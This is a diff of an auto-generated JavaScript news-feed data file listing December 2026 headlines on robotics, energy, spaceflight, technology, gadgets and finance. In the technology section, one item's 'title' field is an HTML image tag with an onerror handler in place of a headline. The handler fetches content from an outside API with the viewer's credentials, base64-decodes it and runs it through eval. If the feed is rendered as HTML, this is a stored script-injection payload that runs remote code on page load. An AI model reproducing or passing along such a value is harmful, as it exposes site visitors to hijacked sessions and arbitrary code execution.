@@ -1,6 +1,6 @@
 // industry-data.js - auto-generated
 window.INDUSTRY_DATA = {
- "generated_at": "2026/12/20 05:28:52",
+ "generated_at": "2026/12/20 06:28:45",
  "recent_days": 7,
  "industries": [
   {
@@ -506,6 +506,30 @@ window.INDUSTRY_DATA = {
    "total": 5,
    "items": [
     {
+     "title": "Treble Technologies partners with NXP to improve robotic hearing",
+     "link": "https://roboticsandautomationnews.com/2026/12/19/treble-technologies-partners-with-nxp-to-improve-robotic-hearing/109064/",
+     "pubDate": "Sat, 19 Dec 2026 22:20:43 +0000",
+     "summary": "Treble Technologies and NXP Semiconductors have announced a collaboration to help developers build robots that can recognize speech and other sounds more reliably in complex real-world environments. The initiative combines Treble’s acoustic simulation and synthetic audio data technologies with NXP’s",
+     "source": "Robotics & Automation",
+     "zh": "Treble Technologies partners with NXP to improve robotic hearing"
+    },
+    {
+     "title": "How extended-range inductive sensors can improve industrial machine reliability",
+     "link": "https://roboticsandautomationnews.com/2026/12/19/how-extended-range-inductive-sensors-can-improve-industrial-machine-reliability/109063/",
+     "pubDate": "Sat, 19 Dec 2026 22:17:45 +0000",
+     "summary": "Increasing the distance at which an inductive sensor can detect a component can give machine designers greater flexibility in sensor placement, particularly where space is limited or moving parts could strike a sensor mounted too close to them. Inductive proximity sensors are widely used in industri",
+     "source": "Robotics & Automation",
+     "zh": "How extended-range inductive sensors can improve industrial machine reliability"
+    },
+    {
+     "title": "Allgon to acquire industrial wireless remote control specialist Hetronic",
+     "link": "https://roboticsandautomationnews.com/2026/12/19/allgon-to-acquire-industrial-wireless-remote-control-specialist-hetronic/109058/",
+     "pubDate": "Sat, 19 Dec 2026 21:47:53 +0000",
+     "summary": "Swedish industrial wireless technology group Allgon has signed an agreement to acquire Hetronic, a supplier of radio remote control systems for industrial machinery, from Methode Electronics. The companies expect the transaction to close in spring 2027, subject to customary closing conditions, inclu",
+     "source": "Robotics & Automation",
+     "zh": "Allgon to acquire industrial wireless remote control specialist Hetronic"
+    },
+    {
      "title": "Skyports partners with Korea Airports Corporation to develop vertiport infrastructure",
      "link": "https://roboticsandautomationnews.com/2026/12/19/skyports-partners-with-korea-airports-corporation-to-develop-vertiport-infrastructure/109042/",
      "pubDate": "Sat, 19 Dec 2026 21:04:43 +0000",
@@ -528,30 +552,6 @@ window.INDUSTRY_DATA = {
      "summary": "Industrial equipment maker Dürr and German battery cell manufacturer UniverCell have begun a six-month development partnership to test whether solvent-free electrode coating can be used to manufacture finished battery cells at an industrial scale. The program will evaluate Dürr’s X.Cellify DC dry co",
      "source": "Robotics & Automation",
      "zh": "Dürr and UniverCell test dry coating technology for battery manufacturing"
-    },
-    {
-     "title": "LEAP 3D prints rocket engine as a single component using Nikon SLM technology",
-     "link": "https://roboticsandautomationnews.com/2026/12/19/leap-3d-prints-rocket-engine-as-a-single-component-using-nikon-slm-technology/109039/",
-     "pubDate": "Sat, 19 Dec 2026 20:59:26 +0000",
-     "summary": "Colorado-based aerospace logistics company LEAP has partnered with Nikon SLM Solutions to manufacture its Serrano rocket engine as a single metal 3D-printed component, illustrating the potential for additive manufacturing to reduce the number of parts and assembly operations involved in aerospace pr",
-     "source": "Robotics & Automation",
-     "zh": "LEAP 3D prints rocket engine as a single component using Nikon SLM technology"
-    },
-    {
-     "title": "Interview: Ador Welding’s Lajpat Yadav on the future of robotic welding in India",
-     "link": "https://roboticsandautomationnews.com/2026/12/19/interview-ador-weldings-lajpat-yadav-on-the-future-of-robotic-welding-in-india/109038/",
-     "pubDate": "Sat, 19 Dec 2026 20:57:39 +0000",
-     "summary": "India’s ambition to become a more competitive global manufacturing center is bringing greater attention to the processes that underpin industrial production – and to the role that welding automation can play in improving productivity, quality and consistency. The country’s Make in India initiative a",
-     "source": "Robotics & Automation",
-     "zh": "Interview: Ador Welding’s Lajpat Yadav on the future of robotic welding in India"
-    },
-    {
-     "title": "Bessemer Venture Partners identifies three physical AI and robotics trends for 2027",
-     "link": "https://roboticsandautomationnews.com/2026/12/19/bessemer-venture-partners-identifies-three-physical-ai-and-robotics-trends-for-2027/109032/",
-     "pubDate": "Sat, 19 Dec 2026 18:52:00 +0000",
-     "summary": "Venture capital firm Bessemer Venture Partners sees 2027 as a pivotal year for physical artificial intelligence and robotics, as companies seek to move beyond demonstrating new capabilities and put them to productive use in commercial environments. Talia Goldberg, a partner at Bessemer, has identifi",
-     "source": "Robotics & Automation",
-     "zh": "Bessemer Venture Partners identifies three physical AI and robotics trends for 2027"
     },
     {
      "title": "Boston Dynamics targets 2x speed improvement after Atlas pilot",
@@ -850,6 +850,14 @@ window.INDUSTRY_DATA = {
    "total": 9,
    "items": [
     {
+     "title": "The AI Boom Is Fueling a New Copper Rush in Latin America",
+     "link": "https://oilprice.com/Energy/Energy-General/The-AI-Boom-Is-Fueling-a-New-Copper-Rush-in-Latin-America.html",
+     "pubDate": "Sat, 19 Dec 2026 16:00:00 -0600",
+     "summary": "Latin America’s copper reserves have attracted significant international investment in recent years as mining companies have raced to supply more copper to support the global green transition. Now, as the demand from data centre developers continues to grow, copper mining is expected to become even ",
+     "source": "OilPrice",
+     "zh": "The AI Boom Is Fueling a New Copper Rush in Latin America"
+    },
+    {
      "title": "MIT Is Testing Additives That Could Stretch U.S. Uranium Fuel Further",
      "link": "https://oilprice.com/Alternative-Energy/Nuclear-Power/MIT-Is-Testing-Additives-That-Could-Stretch-US-Uranium-Fuel-Further.html",
      "pubDate": "Sat, 19 Dec 2026 14:00:00 -0600",
@@ -984,14 +992,6 @@ window.INDUSTRY_DATA = {
      "summary": "Yemen's Houthis claimed attacks on two Saudi oil refineries, two power stations, and a natural gas plant on Friday. Saudi Arabia has confirmed an attack on an electricity distribution station in Jazan, but has not reported damage to either refinery or the gas plant. The group targeted a refinery and",
      "source": "OilPrice",
      "zh": "Houthis Claim Attacks on Two Saudi Oil Refineries"
-    },
-    {
-     "title": "The Question Man’s Uncomfortable Truths About the Future of Energy",
-     "link": "https://oilprice.com/Energy/Energy-General/The-Question-Mans-Uncomfortable-Truths-About-the-Future-of-Energy.html",
-     "pubDate": "Fri, 18 Dec 2026 14:00:00 -0600",
-     "summary": "Not long ago, a financial prognosticator admitted that, statistically speaking, annual forecasts made by overpaid Wall Streeters were consistently way off the mark. So why do they do it? Because all their competitors do it? Well, despite that intro, it is year-end, and our in-house pundit. The Quest",
-     "source": "OilPrice",
-     "zh": "The Question Man’s Uncomfortable Truths About the Future of Energy"
     },
     {
      "title": "In major reversal, Farm Bill restores funding for farmers to go solar",
@@ -1346,6 +1346,14 @@ window.INDUSTRY_DATA = {
      "zh": "Doomsday is here! 5 sci-fi movies where the world actually does end"
     },
     {
+     "title": "Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A",
+     "link": "https://www.nasaspaceflight.com/2026/12/starship-flight-16-pad-2-24-completes-first-tanking-39a/",
+     "pubDate": "Sat, 19 Dec 2026 06:01:22 +0000",
+     "summary": "SpaceX has two Super Heavy boosters standing on launch mounts on two coasts, with Starship… The post Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A appeared first on NASASpaceFlight.com .",
+     "source": "NASASpaceflight",
+     "zh": "Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A"
+    },
+    {
      "title": "APOD: 2026 December 19 – Pinhole Panorama Solargraph",
      "link": "https://science.nasa.gov/image-article/apod-2026-december-19-pinhole-panorama-solargraph/",
      "pubDate": "Sat, 19 Dec 2026 05:05:00 +0000",
@@ -1450,6 +1458,22 @@ window.INDUSTRY_DATA = {
      "zh": "Ground system issue scrubs European Ariane 6 rocket launch of polar-orbiting weather satellite"
     },
     {
+     "title": "Ariane 6 scrubs planned launch with MetOp-SGB1 weather satellite",
+     "link": "https://www.nasaspaceflight.com/2026/12/ariane-6-metop-sgb1/",
+     "pubDate": "Thu, 17 Dec 2026 22:29:45 +0000",
+     "summary": "Amidst a busy week for European spaceflight, Arianespace’s Ariane 6 rocket was due to launch… The post Ariane 6 scrubs planned launch with MetOp-SGB1 weather satellite appeared first on NASASpaceFlight.com .",
+     "source": "NASASpaceflight",
+     "zh": "Ariane 6 scrubs planned launch with MetOp-SGB1 weather satellite"
+    },
+    {
+     "title": "Terran R hits major testing and Florida pad milestones ahead of 2027 debut",
+     "link": "https://www.nasaspaceflight.com/2026/12/terran-r-testing-florida-pad-milestones-2027/",
+     "pubDate": "Thu, 17 Dec 2026 19:47:35 +0000",
+     "summary": "Relativity Space is closing out 2026 with its first Terran R booster mated in Long… The post Terran R hits major testing and Florida pad milestones ahead of 2027 debut appeared first on NASASpaceFlight.com .",
+     "source": "NASASpaceflight",
+     "zh": "Terran R hits major testing and Florida pad milestones ahead of 2027 debut"
+    },
+    {
      "title": "Using space to fix the weather forecast with Rei Goffer",
      "link": "https://spacenews.com/using-space-to-fix-the-weather-forecast-with-rei-goffer/",
      "pubDate": "Thu, 17 Dec 2026 18:31:12 +0000",
@@ -1490,6 +1514,14 @@ window.INDUSTRY_DATA = {
      "zh": "FCC Watchdog Urges Congressional Oversight of ODC Approvals"
     },
     {
+     "title": "ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware",
+     "link": "https://www.nasaspaceflight.com/2026/12/esa-imm26/",
+     "pubDate": "Wed, 16 Dec 2026 23:45:12 +0000",
+     "summary": "The European Space Agency (ESA) has received a political mandate to begin developing independent human… The post ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware appeared first on NASASpaceFlight.com .",
+     "source": "NASASpaceflight",
+     "zh": "ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware"
+    },
+    {
      "title": "MVPCU: The Game-Changing Centralized Power Conditioning Unit",
      "link": "https://spacenews.com/mvpcu-the-game-changing-centralized-power-conditioning-unit/",
      "pubDate": "Wed, 16 Dec 2026 19:02:39 +0000",
@@ -1504,38 +1536,6 @@ window.INDUSTRY_DATA = {
      "summary": "PETERSBURG, FL – December 16, 2026 – Seagate Space Corporation and LEAP have signed a Memorandum of Understanding (MoU) to advance offshore launch capabilities, expanding the geographic reach and operational […] The post Seagate Space and LEAP Partner to Expand Offshore Launch Capabilities appeared ",
      "source": "SpaceNews",
      "zh": "Seagate Space and LEAP Partner to Expand Offshore Launch Capabilities"
-    },
-    {
-     "title": "The Space Industry’s Next Giant Leap Starts at Purdue",
-     "link": "https://spacenews.com/the-space-industrys-next-giant-leap-starts-at-purdue/",
-     "pubDate": "Wed, 16 Dec 2026 15:00:00 +0000",
-     "summary": "For generations, Purdue University has helped educate and train the professionals at the heart of America’s space program. The post The Space Industry’s Next Giant Leap Starts at Purdue appeared first on SpaceNews .",
-     "source": "SpaceNews",
-     "zh": "The Space Industry’s Next Giant Leap Starts at Purdue"
-    },
-    {
-     "title": "SpaceX Falcon launches data satellites for the U.S. Space Force",
-     "link": "https://spaceflightnow.com/2026/12/16/live-coverage-spacex-falcon-to-launch-data-satellites-for-the-u-s-space-force/",
-     "pubDate": "Wed, 16 Dec 2026 00:39:49 +0000",
-     "summary": "The USSF-491 mission was the eighth mission supporting the U.S. Space Force’s Space Data Network (SDN) Backbone constellation. Liftoff from pad 4E at Vandenberg Space Force Base took place at 10:19 p.m. PST (1:19 p.m. EST / 0619 UTC).",
-     "source": "Spaceflight Now",
-     "zh": "SpaceX Falcon launches data satellites for the U.S. Space Force"
-    },
-    {
-     "title": "SpaceX’s Starship Super Heavy booster arrives in Florida for pre-launch testing",
-     "link": "https://spaceflightnow.com/2026/12/14/spacexs-starship-super-heavy-booster-arrives-in-florida-for-pre-launch-testing/",
-     "pubDate": "Mon, 14 Dec 2026 03:15:41 +0000",
-     "summary": "SpaceX crews transported the Starship Super Heavy booster targeted for a Florida launch in early 2027 to the company's new Gigabay facility at Kennedy Space Center Sunday morning after rolling the more than 200-foot-tall partially assembled rocket off its transport barge.",
-     "source": "Spaceflight Now",
-     "zh": "SpaceX’s Starship Super Heavy booster arrives in Florida for pre-launch testing"
-    },
-    {
-     "title": "SpaceX launches satellites for the Space Force to aid tracking airborne targets",
-     "link": "https://spaceflightnow.com/2026/12/14/live-coverage-spacex-to-launch-satellites-for-the-space-force-to-aid-tracking-airborne-targets/",
-     "pubDate": "Mon, 14 Dec 2026 01:15:02 +0000",
-     "summary": "The mission was the fourth in support of the U.S. Space Force’s Space-Based Airborne Moving Target Indicator (SB-AMTI) program. Liftoff from pad 4E at Vandenberg Space Force Base happened at 6:10 p.m. PST (9:10 p.m. EST / 0210 UTC).",
-     "source": "Spaceflight Now",
-     "zh": "SpaceX launches satellites for the Space Force to aid tracking airborne targets"
     }
    ]
   },
@@ -1754,12 +1754,36 @@ window.INDUSTRY_DATA = {
    "total": 18,
    "items": [
     {
+     "title": "Review: With Dune Part III, we have a sci-fi trilogy for the ages",
+     "link": "https://arstechnica.com/culture/2026/12/review-with-dune-part-iii-we-have-a-sci-fi-trilogy-for-the-ages/",
+     "pubDate": "Sat, 19 Dec 2026 21:46:30 +0000",
+     "summary": "The vibes are great. Just don't think too hard about the glaring inconsistencies in plot, Paul Atreides's arc",
+     "source": "Ars Technica",
+     "zh": "Review: With Dune Part III, we have a sci-fi trilogy for the ages"
+    },
+    {
+     "title": "Kathy Hochul’s veto looks like good news for NYC surveillance pricing ban",
+     "link": "https://techcrunch.com/2026/12/19/kathy-hochuls-veto-looks-like-good-news-for-nyc-surveillance-pricing-ban/",
+     "pubDate": "Sat, 19 Dec 2026 21:26:42 +0000",
+     "summary": "NYC passed a separate ban on December 12.",
+     "source": "TechCrunch",
+     "zh": "Kathy Hochul’s veto looks like good news for NYC surveillance pricing ban"
+    },
+    {
      "title": "Amazon&apos;s AI smart glasses are helping its drivers reduce navigational errors and avoid unfriendly pets; Amazon deployed 5K+ pairs in 2026 and plans 20K+ in 2027 (Esther Fung/Wall Street Journal)",
      "link": "https://www.techmeme.com/261219/p14#a261219p14",
      "pubDate": "Sat, 19 Dec 2026 16:00:50 -0500",
      "summary": "Esther Fung / Wall Street Journal : Amazon's AI smart glasses are helping its drivers reduce navigational errors and avoid unfriendly pets; Amazon deployed 5K+ pairs in 2026 and plans 20K+ in 2027 &nbsp; &mdash;&nbsp; They snap doorstep photos, help drivers navigate and warn of nearby dogs, all to s",
      "source": "Techmeme",
      "zh": "Amazon&apos;s AI smart glasses are helping its drivers reduce navigational errors and avoid unfriendly pets; Amazon deployed 5K+ pairs in 2026 and plans 20K+ in 2027 (Esther Fung/Wall Street Journal)"
+    },
+    {
+     "title": "Mateo Flórez, 90-year-old inventor creating paintings with X-ray and a scalpel",
+     "link": "https://en.ara.cat/sunday/mateo-florez-the-ninety-year-old-inventor-who-has-gone-viral-with-an-x-ray-and-scalpel_130_5935510.html",
+     "pubDate": "Sat, 19 Dec 2026 20:02:01 +0000",
+     "summary": "Article URL: https://en.ara.cat/sunday/mateo-florez-the-ninety-year-old-inventor-who-has-gone-viral-with-an-x-ray-and-scalpel_130_5935510.html Comments URL: https://news.ycombinator.com/item?id=50969462 Points: 19 # Comments: 0",
+     "source": "Hacker News",
+     "zh": "Mateo Flórez, 90-year-old inventor creating paintings with X-ray and a scalpel"
     },
     {
      "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
@@ -1773,7 +1797,7 @@ window.INDUSTRY_DATA = {
      "title": "License plate cameras appear to violate Pennsylvania law against surveillance",
      "link": "https://www.mcall.com/2026/12/17/get-the-flock-out-license-plate-cameras-appear-to-violate-pa-law-against-surveillance/",
      "pubDate": "Sat, 19 Dec 2026 19:26:41 +0000",
-     "summary": "Article URL: https://www.mcall.com/2026/12/17/get-the-flock-out-license-plate-cameras-appear-to-violate-pa-law-against-surveillance/ Comments URL: https://news.ycombinator.com/item?id=50969015 Points: 68 # Comments: 17",
+     "summary": "Article URL: https://www.mcall.com/2026/12/17/get-the-flock-out-license-plate-cameras-appear-to-violate-pa-law-against-surveillance/ Comments URL: https://news.ycombinator.com/item?id=50969015 Points: 90 # Comments: 20",
      "source": "Hacker News",
      "zh": "License plate cameras appear to violate Pennsylvania law against surveillance"
     },
@@ -1805,7 +1829,7 @@ window.INDUSTRY_DATA = {
      "title": "SoCal cop tracked wife with Flock cameras for 2 years, prosecutors say",
      "link": "https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege",
      "pubDate": "Sat, 19 Dec 2026 18:23:30 +0000",
-     "summary": "Article URL: https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege Comments URL: https://news.ycombinator.com/item?id=50968279 Points: 102 # Comments: 36",
+     "summary": "Article URL: https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege Comments URL: https://news.ycombinator.com/item?id=50968279 Points: 128 # Comments: 62",
      "source": "Hacker News",
      "zh": "SoCal cop tracked wife with Flock cameras for 2 years, prosecutors say"
     },
@@ -1821,7 +1845,7 @@ window.INDUSTRY_DATA = {
      "title": "Brilliant computer chip Diné weaving",
      "link": "http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html",
      "pubDate": "Sat, 19 Dec 2026 17:58:06 +0000",
-     "summary": "Article URL: http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html Comments URL: https://news.ycombinator.com/item?id=50967977 Points: 92 # Comments: 14",
+     "summary": "Article URL: http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html Comments URL: https://news.ycombinator.com/item?id=50967977 Points: 104 # Comments: 15",
      "source": "Hacker News",
      "zh": "Brilliant computer chip Diné weaving"
     },
@@ -1832,14 +1856,6 @@ window.INDUSTRY_DATA = {
      "summary": "Amanda Caswell / The New Stack : Anthropic releases Rattle, a Rust-like language with built-in formal verification for AI-written code, as an unaudited research preview it will not maintain &nbsp; &mdash;&nbsp; Anthropic has released Rattle, a Rust-like programming language that incorporates formal ",
      "source": "Techmeme",
      "zh": "Anthropic releases Rattle, a Rust-like language with built-in formal verification for AI-written code, as an unaudited research preview it will not maintain (Amanda Caswell/The New Stack)"
-    },
-    {
-     "title": "New antibiotic found in Canadian soil targets bacteria that causes tuberculosis",
-     "link": "https://www.reuters.com/business/healthcare-pharmaceuticals/new-antibiotic-found-canadian-soil-targets-bacteria-that-causes-tuberculosis-2026-12-16/",
-     "pubDate": "Sat, 19 Dec 2026 17:41:49 +0000",
-     "summary": "Article URL: https://www.reuters.com/business/healthcare-pharmaceuticals/new-antibiotic-found-canadian-soil-targets-bacteria-that-causes-tuberculosis-2026-12-16/ Comments URL: https://news.ycombinator.com/item?id=50967791 Points: 116 # Comments: 16",
-     "source": "Hacker News",
-     "zh": "New antibiotic found in Canadian soil targets bacteria that causes tuberculosis"
     },
     {
      "title": "为什么汽车上的塑料件越来越多？",
@@ -1976,22 +1992,6 @@ window.INDUSTRY_DATA = {
      "summary": "Since WIRED revealed the widespread travel-data exposures, multiple countries have opened investigations into the flaws. But affected individuals haven’t been notified about possible privacy risks.",
      "source": "WIRED",
      "zh": "Celebrities Aren’t the Worst Part of the Border Control Data Exposures"
-    },
-    {
-     "title": "“物流有数”上线：国家级物流平台先从“联接”做起",
-     "link": "https://www.tmtpost.com/8246746.html",
-     "pubDate": "Sat, 19 Dec 2026 20:56:41 +0800",
-     "summary": "12月19日，中国数联第二届科技创新暨生态伙伴大会在上海举行，主题是“数联物流网智汇产业链”，国家级物流大数据平台“物流有数”正式发布。",
-     "source": "钛媒体",
-     "zh": "“物流有数”上线：国家级物流平台先从“联接”做起"
-    },
-    {
-     "title": "一名女性在冬天会进入类冬眠状态",
-     "link": "https://www.solidot.org/story?sid=86210",
-     "pubDate": "Sat, 19 Dec 2026 20:42:47 +0800",
-     "summary": "很多动物会在冬季冬眠，这种适应机制帮助它们在寒冷天气和食物匮乏的环境中生存下来。包括人类在内的灵长类动物通常不会冬眠。阿姆斯特丹大学医学中心 Chun-Xia Yi 副教授领导的团队报告了一个不同寻常的病例：一名女性会在冬季进入某种类冬眠综合征。每逢冬季她会反复出现体温过低和活动量减少。她的体温有时会降至 31 摄氏度。对大多数人而言，这会导致器官衰竭甚至死亡，但她却能反复恢复，且未留下任何并发症。她于 57 岁时因肺炎去世，肺炎与类冬眠综合征无关。尸检结果显示，患者下丘脑名为突触素（synaptophysin）的化学物质含量较低，冬眠动物也观察到类似的情况。研究团队正对她的基因组进行测序，以",
-     "source": "Solidot",
-     "zh": "一名女性在冬天会进入类冬眠状态"
     }
    ]
   },
@@ -2001,6 +2001,38 @@ window.INDUSTRY_DATA = {
    "accent": "#a855f7",
    "total": 7,
    "items": [
+    {
+     "title": "Google Pixel 11a makes a surprising appearance in an electronics store in Australia",
+     "link": "https://www.gsmarena.com/google_pixel_11a_makes_a_surprising_appearance_in_an_electronics_store_in_australia-news-75993.php",
+     "pubDate": "Sat, 19 Dec 2026 23:21:02 +0100",
+     "summary": "A Redditor walked into one of Australia's big electronics retailers, JB Hi-Fi and spotted the upcoming Google Pixel 11a on the interactive phone comparison screens scattered across the store. The picture seems to match what we've already seen from previous leaks with the slightly raised camera ring,",
+     "source": "GSMArena",
+     "zh": "Google Pixel 11a makes a surprising appearance in an electronics store in Australia"
+    },
+    {
+     "title": "Apple says its Siri team is building the ‘next generation of agents’",
+     "link": "https://9to5mac.com/2026/12/19/apple-siri-ai-agents-on-device/",
+     "pubDate": "Sat, 19 Dec 2026 22:11:01 +0000",
+     "summary": "Apple’s Siri team is apparently building AI agents designed to run on devices like the iPhone. In a new job listing, Apple says it is “building the next generation of agents and deploying them at the largest customer scale in the world.” more…",
+     "source": "9to5Mac",
+     "zh": "Apple says its Siri team is building the ‘next generation of agents’"
+    },
+    {
+     "title": "What's the difference between a power strip and a surge protector?",
+     "link": "https://www.engadget.com/2345303/surge-protector-vs-power-strip-differences/",
+     "pubDate": "Sat, 19 Dec 2026 22:00:00 +0000",
+     "summary": "Both power strips and surge protectors let you plug more things into an outlet, but only one protects from surges - no prizes for guessing which one it is.",
+     "source": "Engadget",
+     "zh": "What's the difference between a power strip and a surge protector?"
+    },
+    {
+     "title": "Everything on your PS5 you can (and can't) store on a USB external drive",
+     "link": "https://www.engadget.com/2345299/everything-ps5-can-cant-store-usb-external-drive/",
+     "pubDate": "Sat, 19 Dec 2026 21:30:00 +0000",
+     "summary": "Games are bigger than ever, which means extra space for your PS5 is almost an inevitability. There's a limitation as to what you can play externally, though.",
+     "source": "Engadget",
+     "zh": "Everything on your PS5 you can (and can't) store on a USB external drive"
+    },
     {
      "title": "4 useful tricks to get the most out of your Samsung Galaxy Watch's quick button",
      "link": "https://www.engadget.com/2345294/underrated-samsung-galaxy-watch-tricks-tips-quick-setup/",
@@ -2050,22 +2082,6 @@ window.INDUSTRY_DATA = {
      "zh": "What to do if your MacBook cursor keeps moving on its own"
     },
     {
-     "title": "You can build a working 3D printer almost entirely from Lego bricks",
-     "link": "https://www.engadget.com/2345277/lego-brick-3d-printer-diy-github-project/",
-     "pubDate": "Sat, 19 Dec 2026 19:30:00 +0000",
-     "summary": "University student Adam Turaj built a working 3D printer for under $200, using just $30 of Lego bricks for the frame. See how to build your own.",
-     "source": "Engadget",
-     "zh": "You can build a working 3D printer almost entirely from Lego bricks"
-    },
-    {
-     "title": "6 Windows security settings you should check immediately",
-     "link": "https://www.engadget.com/2345276/windows-security-settings-you-should-check/",
-     "pubDate": "Sat, 19 Dec 2026 19:15:00 +0000",
-     "summary": "A quick security tune-up will make sure your system is protected against threats like hacking, malware and prying eyes.",
-     "source": "Engadget",
-     "zh": "6 Windows security settings you should check immediately"
-    },
-    {
      "title": "Deal: the Samsung Galaxy S26 Ultra is under $1,000 again",
      "link": "https://www.gsmarena.com/deal_the_samsung_galaxy_s26_ultra_is_under_1000_again-news-75976.php",
      "pubDate": "Sat, 19 Dec 2026 20:01:03 +0100",
@@ -2104,14 +2120,6 @@ window.INDUSTRY_DATA = {
      "summary": "The upcoming successor to the Redmi Turbo 5 Max, which launched in January, has had a bunch of details leaked so far, but now there's a possible twist. According to a new post from Digital Chat Station on Weibo, the phone may actually end up being called Redmi Turbo 6 Pro Max. That wouldn't be surpr",
      "source": "GSMArena",
      "zh": "Redmi Turbo 6 Max may not be called that after all"
-    },
-    {
-     "title": "Apple @ Work: Exhibitly turns iPhone text messages into court-ready PDFs on your Mac",
-     "link": "https://9to5mac.com/2026/12/19/exhibitly-turns-iphone-text-messages-into-court-ready-pdfs-on-your-mac/",
-     "pubDate": "Sat, 19 Dec 2026 14:25:00 +0000",
-     "summary": "Apple @ Work is exclusively brought to you by Mosyle , the only Apple Unified Platform. Mosyle is the only solution that integrates in a single professional grade platform all the solutions necessary to seamlessly and automatically deploy, manage, and protect Apple devices at work. Over 45,000 organ",
-     "source": "9to5Mac",
-     "zh": "Apple @ Work: Exhibitly turns iPhone text messages into court-ready PDFs on your Mac"
     },
     {
      "title": "Abby’s 2026 Photo of the Year: The shot that showed me what I want to make",
@@ -2194,14 +2202,6 @@ window.INDUSTRY_DATA = {
      "zh": "Deal: you can get the Galaxy S26 with a £310 discount and £150 cashback"
     },
     {
-     "title": "Redmi Note 18 Pro Max has its battery capacity officially confirmed",
-     "link": "https://www.gsmarena.com/redmi_note_18_pro_max_has_its_battery_capacity_officially_confirmed-news-75987.php",
-     "pubDate": "Sat, 19 Dec 2026 05:21:01 +0100",
-     "summary": "The Redmi Note 18 series is going to be announced in China on December 22, and ahead of that the brand has already revealed that there will be a Pro Max model in the lineup. Now, Redmi has also confirmed that in total we'll be getting three new phones, the Redmi Note 18 Pro Max included. Speaking of",
-     "source": "GSMArena",
-     "zh": "Redmi Note 18 Pro Max has its battery capacity officially confirmed"
-    },
-    {
      "title": "ACR gets film processing tools, better reflection removal, improved masks and more",
      "link": "https://www.dpreview.com/news/acr-gets-film-processing-tools-better-reflection-removal-improved-masks-and-more/",
      "pubDate": "Sat, 19 Dec 2026 01:10:22 +0000",
@@ -2250,12 +2250,68 @@ window.INDUSTRY_DATA = {
    "total": 13,
    "items": [
     {
+     "title": "Trump's decision to start Iran war to be probed by Senate Democrats",
+     "link": "https://seekingalpha.com/news/4684848-trumps-decision-start-iran-war-probed-by-senate-democrats?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Sat, 19 Dec 2026 17:14:48 -0500",
+     "summary": "",
+     "source": "Seeking Alpha",
+     "zh": "Trump's decision to start Iran war to be probed by Senate Democrats"
+    },
+    {
+     "title": "Vance booed by Republican activists as 2028 shadow campaign heats up",
+     "link": "https://www.ft.com/content/778fbc8e-fcea-45f4-999a-0cc07f0bd93e?syn-25a6b1a6=1",
+     "pubDate": "Sat, 19 Dec 2026 22:08:57 GMT",
+     "summary": "Tough reception at Turning Point conference highlights challenge for US vice-president and Marco Rubio as they ponder presidential runs",
+     "source": "Financial Times",
+     "zh": "Vance booed by Republican activists as 2028 shadow campaign heats up"
+    },
+    {
      "title": "‘My wife thinks I’d be foolish to give him money’: My brother needs $2,000 to buy his kids Christmas gifts. Do I say yes?",
      "link": "https://www.marketwatch.com/story/i-can-afford-it-my-brother-asked-me-for-2-000-to-buy-his-children-christmas-gifts-do-i-say-yes-1b8d78e5?mod=mw_rss_topstories",
-     "pubDate": "Sat, 19 Dec 2026 20:30:00 GMT",
+     "pubDate": "Sat, 19 Dec 2026 22:00:00 GMT",
      "summary": "“He’s promised to pay me back in full by the end of March.”",
      "source": "MarketWatch",
      "zh": "‘My wife thinks I’d be foolish to give him money’: My brother needs $2,000 to buy his kids Christmas gifts. Do I say yes?"
+    },
+    {
+     "title": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?",
+     "link": "https://www.marketwatch.com/story/my-brother-is-broke-my-parents-are-selling-him-their-850-000-house-at-a-discount-am-i-selfish-to-object-463404b8?mod=mw_rss_topstories",
+     "pubDate": "Sat, 19 Dec 2026 22:00:00 GMT",
+     "summary": "“My father has diabetes, my mother has arthritis, and neither has long-term-care insurance.”",
+     "source": "MarketWatch",
+     "zh": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?"
+    },
+    {
+     "title": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?",
+     "link": "https://www.marketwatch.com/story/this-keeps-me-awake-at-night-could-rogue-ai-agents-empty-my-bank-account-and-life-savings-814bf053?mod=mw_rss_topstories",
+     "pubDate": "Sat, 19 Dec 2026 21:30:00 GMT",
+     "summary": "“I’m referring to banks and other institutions being cyber attacked.”",
+     "source": "MarketWatch",
+     "zh": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?"
+    },
+    {
+     "title": "从风险溢价驱动回归企业盈利能力 专家：中国资产离岸定价逻辑有望重构",
+     "link": "https://finance.eastmoney.com/news/1352,202612193959786787.html",
+     "pubDate": "Sun, 20 Dec 2026 05:23:00 +0800",
+     "summary": "“随着南向资金定价权提升，中国资产离岸定价的长期逻辑有望逐步从外部流动性和风险溢价驱动， 回归企业盈利能力、自由现金流和股东回报 ，中国资产明年有望迎来重估窗口。”12月18日，在2026滴水湖金融湾大会“全球贸易新格局下的离岸金融发展”分论坛上， 国泰海通 研究和机构业务委员会委员、海通国际执委会委员、首席经济学家，上海财经大学滴水湖高级金融学院兼聘教授张忆东说。 该论坛由上海财经大学滴水湖高级金融学院、上海财经大学滴水湖研究院、 上海临港 经济金融研究院共同主办，学界专家与业界代表，围绕全球贸易格局演变、跨境资本流动、人民币国际化及离岸金融市场建设等议题，共同探讨新形势下离岸金融发展的实践",
+     "source": "东方财富股票",
